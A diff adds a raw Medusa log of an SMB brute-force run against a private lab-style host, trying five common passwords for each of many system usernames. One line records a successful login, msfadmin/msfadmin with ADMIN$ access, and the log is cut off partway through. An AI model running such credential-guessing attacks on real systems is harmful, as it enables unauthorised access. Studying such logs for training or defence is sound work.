@@ -1,0 +1,284 @@
+Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+
+GENERAL: Parallel Hosts: 1 Parallel Logins: 1
+GENERAL: Total Hosts: 1 
+GENERAL: Total Users: 35
+GENERAL: Total Passwords: 5
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: games (1 of 35, 0 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: games (1 of 35, 0 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: games (1 of 35, 0 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: games (1 of 35, 0 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: games (1 of 35, 0 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: nobody (2 of 35, 1 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: nobody (2 of 35, 1 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: nobody (2 of 35, 1 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: nobody (2 of 35, 1 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: nobody (2 of 35, 1 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bind (3 of 35, 2 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bind (3 of 35, 2 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:32 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bind (3 of 35, 2 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bind (3 of 35, 2 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bind (3 of 35, 2 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proxy (4 of 35, 3 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proxy (4 of 35, 3 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proxy (4 of 35, 3 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proxy (4 of 35, 3 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proxy (4 of 35, 3 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: syslog (5 of 35, 4 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: syslog (5 of 35, 4 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: syslog (5 of 35, 4 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: syslog (5 of 35, 4 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: syslog (5 of 35, 4 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:33 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (6 of 35, 5 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (6 of 35, 5 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (6 of 35, 5 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (6 of 35, 5 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (6 of 35, 5 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: www-data (7 of 35, 6 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: www-data (7 of 35, 6 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: www-data (7 of 35, 6 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: www-data (7 of 35, 6 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: www-data (7 of 35, 6 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (8 of 35, 7 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (8 of 35, 7 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (8 of 35, 7 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:34 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (8 of 35, 7 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (8 of 35, 7 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: news (9 of 35, 8 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: news (9 of 35, 8 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: news (9 of 35, 8 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: news (9 of 35, 8 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: news (9 of 35, 8 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: postgres (10 of 35, 9 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: postgres (10 of 35, 9 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: postgres (10 of 35, 9 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: postgres (10 of 35, 9 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: postgres (10 of 35, 9 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bin (11 of 35, 10 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bin (11 of 35, 10 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:35 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bin (11 of 35, 10 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bin (11 of 35, 10 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: bin (11 of 35, 10 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mail (12 of 35, 11 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mail (12 of 35, 11 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mail (12 of 35, 11 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mail (12 of 35, 11 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mail (12 of 35, 11 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: distccd (13 of 35, 12 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: distccd (13 of 35, 12 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: distccd (13 of 35, 12 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: distccd (13 of 35, 12 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: distccd (13 of 35, 12 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:36 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proftpd (14 of 35, 13 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proftpd (14 of 35, 13 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proftpd (14 of 35, 13 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proftpd (14 of 35, 13 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: proftpd (14 of 35, 13 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: dhcp (15 of 35, 14 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: dhcp (15 of 35, 14 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: dhcp (15 of 35, 14 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: dhcp (15 of 35, 14 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: dhcp (15 of 35, 14 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: daemon (16 of 35, 15 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: daemon (16 of 35, 15 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: daemon (16 of 35, 15 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:37 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: daemon (16 of 35, 15 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: daemon (16 of 35, 15 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sshd (17 of 35, 16 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sshd (17 of 35, 16 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sshd (17 of 35, 16 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sshd (17 of 35, 16 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sshd (17 of 35, 16 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: man (18 of 35, 17 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: man (18 of 35, 17 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: man (18 of 35, 17 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: man (18 of 35, 17 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: man (18 of 35, 17 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: lp (19 of 35, 18 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: lp (19 of 35, 18 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:38 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: lp (19 of 35, 18 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: lp (19 of 35, 18 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: lp (19 of 35, 18 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mysql (20 of 35, 19 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mysql (20 of 35, 19 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mysql (20 of 35, 19 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mysql (20 of 35, 19 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: mysql (20 of 35, 19 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: gnats (21 of 35, 20 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: gnats (21 of 35, 20 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: gnats (21 of 35, 20 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: gnats (21 of 35, 20 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: gnats (21 of 35, 20 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:39 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: libuuid (22 of 35, 21 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: libuuid (22 of 35, 21 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: libuuid (22 of 35, 21 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: libuuid (22 of 35, 21 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: libuuid (22 of 35, 21 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: backup (23 of 35, 22 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: backup (23 of 35, 22 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: backup (23 of 35, 22 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: backup (23 of 35, 22 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: backup (23 of 35, 22 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (24 of 35, 23 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: telnetd (25 of 35, 24 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: telnetd (25 of 35, 24 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: telnetd (25 of 35, 24 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: telnetd (25 of 35, 24 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: telnetd (25 of 35, 24 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sys (26 of 35, 25 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sys (26 of 35, 25 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sys (26 of 35, 25 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sys (26 of 35, 25 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: sys (26 of 35, 25 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: klog (27 of 35, 26 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: klog (27 of 35, 26 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: klog (27 of 35, 26 complete) Password: 123456 (3 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: klog (27 of 35, 26 complete) Password: admin (4 of 5 complete)
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: klog (27 of 35, 26 complete) Password: root (5 of 5 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-11-24 20:19:41 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: postfix (28 of 35, 27 complete) Password: msfadmin (1 of 5 complete)
+2026-11-24 20:19:42 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: postfix (28 of 35, 27 complete) Password: password (2 of 5 complete)
+2026-11-24 20:19:42 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: postfix (28 of 35, 27 complete) Password: 123456 (3 of 5 complete)
